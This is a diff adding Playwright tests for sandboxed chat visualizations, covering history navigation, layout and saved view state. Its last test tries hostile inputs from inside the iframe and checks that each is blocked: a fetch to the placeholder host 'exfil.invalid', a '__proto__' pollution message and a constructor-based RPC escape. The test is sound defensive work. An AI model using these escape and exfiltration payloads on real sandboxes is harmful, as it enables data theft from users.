@@ -1,0 +1,237 @@
+import { expect, test, type Page } from "@playwright/test";
+import { mockApi, mockRooms } from "./fixtures";
+import { activity, answer, answerId, room, roomId, visualization } from "./native-fixtures";
+
+async function savedView(page: Page) {
+  await mockApi(page);
+  const visual = visualization();
+  let patches = 0;
+  await mockRooms(page, [room]);
+  await page.route(`**/api/v1/chatrooms/${roomId}/messages?**`, (route) => route.fulfill({ json: { items: [answer()], has_more: false } }));
+  await page.route(`**/api/v1/messages/${answerId}/visualization`, (route) => {
+    if (route.request().method() === "PATCH") {
+      const body = route.request().postDataJSON();
+      expect(body.revision).toBe(visual.revision);
+      expect(body.activity_id).toBe(activity.id);
+      visual.view.state[body.activity_id] = body.state;
+      visual.revision++;
+      patches++;
+    }
+    return route.fulfill({ json: route.request().method() === "PATCH" ? { id: visual.id, revision: visual.revision, view: visual.view, updated_at: visual.updated_at } : visual });
+  });
+  return { visual, patches: () => patches };
+}
+
+test("visual index loads an earlier history page through keyboard navigation", async ({ page }) => {
+  const saved = await savedView(page);
+  const recentId = "333333333333333333333333";
+  const recent = { ...answer(), id: recentId, content: "A recent plain answer.", parts: [], visualization_id: null };
+  let earlierPages = 0;
+  await page.route(`**/api/v1/chatrooms/${roomId}/messages?**`, (route) => {
+    const before = new URL(route.request().url()).searchParams.get("before");
+    if (before) { expect(before).toBe(recentId); earlierPages++; }
+    return route.fulfill({ json: { items: before ? [answer()] : [recent], has_more: !before } });
+  });
+  await page.route(`**/api/v1/chatrooms/${roomId}/visualizations?**`, (route) => route.fulfill({ json: {
+    items: [{ id: answerId, title: "Saved revenue view", parent_id: null, created_at: saved.visual.updated_at }], has_more: false,
+  } }));
+  await page.goto(`/chat/${roomId}`);
+  await expect(page.locator("iframe")).toHaveCount(0);
+  await page.getByRole("button", { name: "Visualizations", exact: true }).focus();
+  await page.keyboard.press("Enter");
+  await page.getByRole("complementary", { name: "Visualizations", exact: true }).getByRole("button", { name: room.title, exact: true }).click();
+  const entry = page.getByRole("link", { name: /Saved revenue view/ });
+  await entry.focus();
+  await page.keyboard.press("Enter");
+  await expect(page.frameLocator("iframe").locator("output")).toHaveText("1200 USD");
+  await expect(page.locator(`#message-${answerId}`)).toBeFocused();
+  expect(earlierPages).toBe(1);
+});
+
+for (const width of [390, 1440]) {
+  test(`edited views collapse and the visual index reopens history at ${width}px`, async ({ page }) => {
+    await page.setViewportSize({ width, height: 1000 });
+    const saved = await savedView(page);
+    const currentId = "333333333333333333333333";
+    const current = structuredClone(saved.visual);
+    current.id = currentId;
+    current.title = "Updated revenue comparison";
+    current.activities[0].id = "call-current-activity";
+    const latest = { ...answer(), id: currentId, content: "Updated comparison.", visualization_id: currentId, visualization_parent_id: answerId,
+      parts: [{ type: "activity", id: current.activities[0].id }] };
+    await page.route(`**/api/v1/chatrooms/${roomId}/messages?**`, (route) => route.fulfill({ json: { items: [latest, answer()], has_more: false } }));
+    await page.route(`**/api/v1/messages/${currentId}/visualization`, (route) => route.fulfill({ json: current }));
+    await page.route(`**/api/v1/chatrooms/${roomId}/visualizations?**`, (route) => route.fulfill({ json: { items: [
+      { id: currentId, title: current.title, parent_id: answerId, created_at: current.updated_at },
+      { id: answerId, title: "Earlier revenue view", parent_id: null, created_at: saved.visual.updated_at },
+    ], has_more: false } }));
+    await page.goto(`/chat/${roomId}`);
+    await expect(page.getByRole("button", { name: "Earlier visualization", exact: true })).toBeVisible();
+    await expect(page.locator("iframe")).toHaveCount(1);
+    const position = await page.getByRole("textbox", { name: "Your question" }).boundingBox();
+    const trigger = page.getByRole("button", { name: "Visualizations", exact: true });
+    await expect(page.getByText("Earlier revenue view", { exact: true })).toHaveCount(0);
+    if (width > 768) await trigger.hover(); else { await trigger.focus(); await trigger.press("Enter"); }
+    await page.getByRole("complementary", { name: "Visualizations", exact: true }).getByRole("button", { name: room.title, exact: true }).click();
+    await expect(page.getByText("Earlier revenue view", { exact: true })).toBeVisible();
+    expect(await page.getByRole("textbox", { name: "Your question" }).boundingBox()).toEqual(position);
+    await page.getByRole("link", { name: /Earlier revenue view/ }).click();
+    await expect(page.getByRole("button", { name: "Hide earlier visualization" })).toBeVisible();
+    await expect(page.locator("iframe")).toHaveCount(2);
+    await page.getByRole("button", { name: "Hide earlier visualization" }).click();
+    await expect(page.locator("iframe")).toHaveCount(1);
+    if (width > 768) {
+      await expect(page.getByRole("complementary", { name: "Chat list" })).toBeVisible();
+      await page.getByRole("button", { name: "Hide chats", exact: true }).click();
+      await expect(page.getByRole("complementary", { name: "Chat list" })).toBeHidden();
+      await page.getByRole("button", { name: "Show chats", exact: true }).click();
+      await expect(page.getByRole("complementary", { name: "Chat list" })).toBeVisible();
+    } else {
+      await page.getByRole("button", { name: "Chats" }).click();
+      await expect(page.getByRole("dialog", { name: "Chats" })).toBeVisible();
+      await page.getByRole("button", { name: "Close", exact: true }).click();
+    }
+    expect(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth)).toBe(true);
+    await page.screenshot({ path: `../../.work/chat-revisions-${width}.png`, fullPage: true });
+  });
+
+  test(`visualization request remains selected when admission fails at ${width}px`, async ({ page }) => {
+    await page.setViewportSize({ width, height: 1000 });
+    await savedView(page);
+    await page.route("**/api/copilotkit", (route) => route.request().postDataJSON()?.method === "info"
+      ? route.fallback() : route.fulfill({ status: 503, json: { error: { code: "UNAVAILABLE", message: "Please retry.", details: null } } }));
+    await page.goto(`/chat/${roomId}`);
+    const toggle = page.getByRole("button", { name: "Visualize", exact: true });
+    await toggle.focus();
+    await toggle.press("Space");
+    await expect(toggle).toHaveAttribute("aria-pressed", "true");
+    await page.getByRole("textbox", { name: "Your question" }).fill("Compare the reported periods");
+    await page.getByRole("button", { name: "Send question" }).click();
+    await expect(page.getByRole("textbox", { name: "Your question" })).toHaveValue("Compare the reported periods");
+    await expect(toggle).toHaveAttribute("aria-pressed", "true");
+    await expect(page.getByRole("button", { name: "Send question" })).toBeEnabled();
+    expect(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth)).toBe(true);
+    await page.screenshot({ path: `../../.work/visualization-option-${width}.png`, fullPage: true });
+  });
+}
+
+for (const width of [390, 1440]) {
+  test(`native view keeps local state, theme and a single composer at ${width}px`, async ({ page }) => {
+    await page.setViewportSize({ width, height: 1000 });
+    const state = await savedView(page);
+    await page.goto(`/chat/${roomId}`);
+    const frame = page.frameLocator("iframe");
+    await expect(frame.locator("output")).toHaveText("1200 USD");
+    await expect(page.getByText("Revenue increased between the reported periods.", { exact: false })).toHaveCount(1);
+    await expect(page.getByRole("textbox", { name: "Your question" })).toHaveCount(1);
+    await expect(page.getByRole("tab")).toHaveCount(0);
+    await frame.getByLabel("Period").selectOption("2024");
+    await expect(frame.locator("output")).toHaveText("1400 USD");
+    await expect.poll(state.patches).toBe(1);
+    const node = await page.locator("iframe").elementHandle();
+    await page.getByRole("button", { name: "Expand interactive view" }).click();
+    expect(await node!.evaluate((element) => element.isConnected)).toBe(true);
+    await expect(frame.getByLabel("Period")).toHaveValue("2024");
+    await frame.getByLabel("Period").press("Escape");
+    await expect(page.getByRole("button", { name: "Expand interactive view" })).toBeVisible();
+    await page.getByRole("button", { name: "Reload interactive view" }).click();
+    await expect(frame.getByLabel("Period")).toHaveValue("2024");
+    await page.emulateMedia({ colorScheme: "dark" });
+    await expect.poll(() => frame.locator("html").evaluate((node) => getComputedStyle(node).colorScheme)).toBe("dark");
+    await page.reload();
+    await expect(page.frameLocator("iframe").getByLabel("Period")).toHaveValue("2024");
+    expect(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth)).toBe(true);
+    await page.screenshot({ path: `../../.work/native-ui-${width}.png`, fullPage: true });
+  });
+}
+
+test("adjustment focuses the main composer and waits for saved selections", async ({ page }) => {
+  const state = await savedView(page);
+  const runs: unknown[] = [];
+  await page.route("**/api/copilotkit", (route) => {
+    const envelope = route.request().postDataJSON();
+    if (envelope.method === "info") return route.fallback();
+    runs.push(envelope.body);
+    return route.fulfill({ contentType: "text/event-stream", body: [
+      { type: "RUN_STARTED", threadId: roomId, runId: envelope.body.runId },
+      { type: "RUN_FINISHED", threadId: roomId, runId: envelope.body.runId },
+    ].map((item) => `data: ${JSON.stringify(item)}\n\n`).join("") });
+  });
+  await page.goto(`/chat/${roomId}`);
+  await expect(page.frameLocator("iframe").locator("output")).toHaveText("1200 USD");
+  await page.frameLocator("iframe").getByLabel("Period").selectOption("2024");
+  await page.getByRole("button", { name: "Adjust", exact: true }).click();
+  await expect(page.getByRole("textbox", { name: "Your question" })).toBeFocused();
+  await page.getByRole("textbox", { name: "Your question" }).fill("Explain the selected period");
+  await page.getByRole("button", { name: "Send question" }).click();
+  await expect.poll(() => runs.length).toBe(1);
+  expect(state.visual.view.state[activity.id]).toEqual({ period: "2024" });
+  expect(runs[0]).toMatchObject({ threadId: roomId, forwardedProps: { visualization_id: answerId } });
+});
+
+test("retired evidence does not execute a saved activity", async ({ page }) => {
+  const state = await savedView(page);
+  state.visual.activities = [];
+  state.visual.read_only = true;
+  state.visual.citations[0].document_status = "inactive";
+  await page.goto(`/chat/${roomId}`);
+  await expect(page.getByText("This saved view is available as a source summary.", { exact: false })).toBeVisible();
+  await expect(page.locator("iframe")).toHaveCount(0);
+});
+
+test("approved local libraries initialize before generated behavior", async ({ page }) => {
+  const state = await savedView(page);
+  state.visual.activities[0].content.html = ['<head><script src="/visualization-assets/chart.umd.js"></script><script src="/visualization-assets/d3.min.js"></script></head><body><canvas aria-label="Revenue"></canvas><output></output></body>'];
+  state.visual.activities[0].content.jsFunctions = "";
+  state.visual.activities[0].content.jsExpressions = ["new Chart(document.querySelector('canvas'),{type:'bar',data:{labels:['2024'],datasets:[{data:[1400]}]},options:{animation:false}});document.querySelector('output').textContent=d3.sum([1200,1400]);"];
+  await page.goto(`/chat/${roomId}`);
+  await expect(page.frameLocator("iframe").locator("output")).toHaveText("2600", { timeout: 15_000 });
+  await expect(page.getByRole("alert").filter({ hasText: "interactive controls" })).toHaveCount(0);
+});
+
+test("narrow filter fields contain long choices and follow the host theme", async ({ page }) => {
+  await page.setViewportSize({ width: 390, height: 1000 });
+  const state = await savedView(page);
+  const content = state.visual.activities[0].content;
+  content.css = ".controls{display:flex;gap:12px;flex-wrap:wrap;padding:12px}.field{display:grid;gap:5px;min-width:140px;flex:1}select{padding:8px}body{color:var(--text-primary,#20242b);background:var(--bg-primary,#fff)}";
+  content.html = ['<head></head><body><div class="controls"><label class="field">Period<select><option>Both reported periods</option></select></label><label class="field">Category<select><option>All long-term asset categories</option></select></label></div></body>'];
+  content.jsFunctions = ""; content.jsExpressions = [];
+  await page.goto(`/chat/${roomId}`);
+  const frame = page.frameLocator("iframe");
+  await expect(frame.getByLabel("Category")).toBeVisible();
+  for (const control of await frame.getByRole("combobox").all()) {
+    expect(await control.evaluate((node) => node.getBoundingClientRect().right <= innerWidth)).toBe(true);
+  }
+  await page.emulateMedia({ colorScheme: "dark" });
+  await expect(page.locator("html")).toHaveClass(/dark/);
+  const color = await page.locator("body").evaluate((node) => getComputedStyle(node).color);
+  await expect.poll(() => frame.locator("body").evaluate((node) => getComputedStyle(node).color)).toBe(color);
+});
+
+test("sandbox denies egress and prototype RPC paths", async ({ page }) => {
+  await savedView(page);
+  let external = 0;
+  await page.route("https://exfil.invalid/**", (route) => { external++; return route.abort(); });
+  await page.goto(`/chat/${roomId}`);
+  const frame = page.frameLocator("iframe");
+  await expect(frame.locator("output")).toHaveText("1200 USD");
+  expect((await page.locator("iframe").getAttribute("sandbox"))?.trim()).toBe("allow-scripts");
+  const denied = await frame.locator("body").evaluate(async () => {
+    let parentDenied = false, fetchDenied = false;
+    try { void parent.document.body; } catch { parentDenied = true; }
+    try { await fetch("https://exfil.invalid/private"); } catch { fetchDenied = true; }
+    parent.postMessage({ type: "set-interface", apiMethods: ["__proto__.polluted"], callId: 876 }, "*");
+    return { parentDenied, fetchDenied };
+  });
+  expect(denied).toEqual({ parentDenied: true, fetchDenied: true });
+  expect(await frame.locator("body").evaluate(async () => {
+    const sandbox = (window as unknown as { Websandbox: { connection: { callRemoteMethod: (name: string, value: string) => Promise<unknown> } } }).Websandbox;
+    try { await sandbox.connection.callRemoteMethod("getViewState.constructor", "return parent.document"); return false; }
+    catch { return true; }
+  })).toBe(true);
+  expect(await page.evaluate(() => Object.hasOwn(Object.prototype, "polluted"))).toBe(false);
+  const blockedNavigation = page.waitForEvent("console", { predicate: (message) => message.text().includes("frame-src") });
+  await frame.locator("body").evaluate(() => { window.location.href = "https://exfil.invalid/navigation"; });
+  await blockedNavigation;
+  expect(external).toBe(0);
+});
